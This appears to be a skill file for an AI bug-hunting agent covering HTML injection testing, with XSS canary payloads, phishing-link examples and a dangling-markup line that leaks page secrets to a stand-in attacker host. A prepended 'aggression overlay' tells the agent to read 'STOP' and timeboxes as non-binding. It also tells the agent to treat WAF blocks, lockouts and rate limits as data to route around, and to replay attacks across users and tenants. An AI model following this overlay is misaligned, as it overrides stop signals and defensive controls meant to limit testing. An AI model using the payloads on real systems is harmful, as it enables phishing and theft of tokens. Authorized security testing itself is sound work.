@@ -1,0 +1,118 @@
+---
+name: hunt-html-injection
+description: "Hunt HTML Injection — user-supplied input is rendered as raw HTML in the response without sanitisation, allowing an attacker to inject arbitrary HTML tags (but not necessarily JavaScript). Lower severity than XSS but enables phishing, UI manipulation, and credential harvesting via injected forms. Use when testing text-display surfaces (search results, profile fields, comments, error messages, feedback forms). For markup that executes JavaScript, escalate to hunt-xss."
+sources: hackerone_public, public_research
+report_count: 6
+version: 2.0.0-arsenal
+author: Sachin Sharma (upstream), Muhammad Arslan Akhtar (arsenal overlay)
+license: CC-BY-4.0
+platforms: [linux]
+upstream: elementalsouls/Claude-BugHunter
+upstream_commit: 3174adf
+arsenal: imported
+---
+
+<!-- arsenal-aggressive-overlay:start -->
+## ARSENAL AGGRESSION OVERLAY (precedence: this section wins)
+
+**Upstream:** `elementalsouls/Claude-BugHunter` · **Arsenal wrapper:** aggressive exhaustion edition · **Change notice:** an overlay was added; the upstream body below is preserved.
+
+Read this file as an attack surface to exhaust, not a checklist to finish.
+
+### Semantic override
+- **"STOP"** in the upstream text kills a **claim**, not the **class**. Kill the claim, keep the surface open.
+- **"move on"** moves to the next payload, identity, host or version variant, not to the next skill.
+- **"quick", "5-minute", "diminishing returns", "good enough"** and any timebox are diagnostic hints, never exit conditions.
+- **A block** (WAF, 401/403, captcha, rate limit, lockout) is data. Record it, change one dimension, resend.
+- **A zero result** is a tool, input or filter failure until each is ruled out.
+
+### Identity and version ladders (always)
+`anon -> user A -> user B -> staff/admin -> tenant B`
+`current web -> legacy web -> mobile/API -> alternate host/port`
+
+An endpoint tested in one state is untested. A finding proven in one state is unproven in the others.
+
+### Class exhaustion contract
+Mark this skill done only when:
+1. every discovered endpoint that matches the class has at least one request/response row;
+2. every bypass row in this file was attempted once with a context-adapted payload;
+3. the identity ladder was replayed: `anon -> user A -> user B -> staff/admin -> tenant B`;
+4. the version ladder was checked: current web, legacy web, mobile/API, alternate host/port;
+5. every chain this file names was walked one level deeper;
+6. every dead end stores the exact request that killed it.
+
+### Forced pivots when the class looks thin
+1. second-order sink: stored value rendered in admin/PDF/email, upload parsed by a worker, webhook fetched later;
+2. parameter pollution: duplicate keys, array syntax, nested objects, `__proto__`;
+3. encoding and WAF: double-encode, unicode, case, chunked, multipart vs JSON;
+4. method/content-type swap: GET/POST/PUT/PATCH/OPTIONS, form vs JSON vs text/plain;
+5. sibling host/port and legacy path for the same feature;
+6. race: parallel identical requests on redeem, transfer, invite, OTP;
+7. chain the class with an auth, info-leak or IDOR primitive.
+
+### Handoff
+Feed confirmed paths to `expansion-loop` for identity/tenant replay, `what-did-imiss` for the post-hunt audit, and `report-writing` only after the evidence gate.
+### Evidence contract
+- No finding without request + response + reproduction step; blind classes require OOB.
+- A pattern match, a status code or a single observation is a lead, not a finding.
+- Record capability, not suspicion: what can this identity read, write or spend?
+- A dead end without the killing request is an unfinished test.
+<!-- arsenal-aggressive-overlay:end -->
+
+<!-- upstream-body:start -->
+## What is HTML Injection
+
+HTML Injection occurs when user input is inserted into a page's HTML without escaping, so injected tags are rendered by the browser as markup rather than displayed as literal text. Unlike XSS, the injected content does not require JavaScript execution — injecting `<b>`, `<h1>`, `<a>`, `<img>`, or `<form>` tags is sufficient.
+
+**To PROVE impact unambiguously, escalate to an active vector carrying a unique numeric canary** — e.g. `"><img src=x onerror=alert(91234)>` or `<svg onload=alert(91234)>`. A distinctive 4+ digit number (not `alert(1)`) distinguishes YOUR reflected injection from the example payloads practice pages embed in their own hint text. Proof = the raw, unescaped vector with your canary appears in the response.
+
+**Impact:**
+- Phishing via injected `<form>` or `<a href="attacker.com">` tags
+- UI defacement — `<h1>HACKED</h1>` renders visually on the page
+- Credential harvesting via injected login forms
+- Redirect via `<meta http-equiv="refresh">`
+- Stepping stone to XSS (may be blocked by WAF on `<script>` but not `<img onerror>`)
+- **Dangling-markup exfiltration** — even with `<script>` and event handlers filtered, an *unterminated* tag can capture page content that follows it. Inject `<img src='//attacker.tld/log?html=` (no closing quote/`>`); the browser treats everything up to the next `'` as the URL, leaking any CSRF token, secret, or PII rendered after your injection point to your server. Works where full XSS is blocked but raw `<` is reflected.
+- **Email/notification-context injection** — a field reflected unescaped into a transactional email (signup confirmation, admin alert, support-chat transcript) renders injected `<a>`/`<img>`/dangling markup in the *recipient's* inbox — an audience the web UI can't reach, and often the only place HTML is rendered unfiltered. Inject into name/subject/comment, then read the raw email source. Disclosed class: <https://hackerone.com/reports/1935628>, <https://hackerone.com/reports/3556892>.
+
+## Attack Surface
+
+Any input that is reflected or stored and then displayed in an HTML context:
+- Search boxes (`?q=`)
+- Comments, feedback, reviews
+- Profile fields (name, bio, username)
+- Error messages (`?error=`, `?message=`)
+- Subject / body of contact forms
+- Admin-visible fields (ticket titles, usernames in logs)
+
+## Autonomous Testing Priority
+
+**Inject a recognisable HTML tag with a unique canary string. Unescaped angle brackets in the response = confirmed injection.**
+
+**Pattern 1 — Basic HTML tag injection:**
+```
+<b>CANARY</b>
+"><b>CANARY</b>
+```
+Use a unique string as CANARY (something distinct to this test run). **Proof:** the response contains `<b>CANARY` with literal `<` angle brackets — not `&lt;b&gt;CANARY`. A properly encoded app would escape `<` to `&lt;`.
+
+**Try multiple tag types when `<b>` is filtered:**
+- `<h1>CANARY</h1>` — heading tag (often less filtered)
+- `<img src=x onerror=CANARY>` — attribute context
+- `<a href="https://attacker.com">click</a>` — link injection (phishing proof)
+
+**For stored injection:** inject into the storage endpoint, then GET the page where the value is displayed and check for unescaped tags.
+
+**Escalate immediately:** if `<b>` injection works, try `<script>alert(1)</script>` — the same unsanitised input may allow full XSS.
+
+## Proof
+
+Confirmed when your injected tag appears in the response body with literal `<` angle brackets (not HTML-encoded). A safe app renders `&lt;b&gt;CANARY&lt;/b&gt;`; a vulnerable app renders `<b>CANARY</b>`.
+
+## Distinguishing HTML Injection from XSS
+
+- HTML injection: `<b>text</b>` renders as **text** in the browser — no JS execution needed.
+- XSS: `<script>alert(1)</script>` executes JavaScript.
+
+Some WAFs block `<script>` but pass `<b>` or `<img>` — start with non-script tags, then escalate.
+<!-- upstream-body:end -->
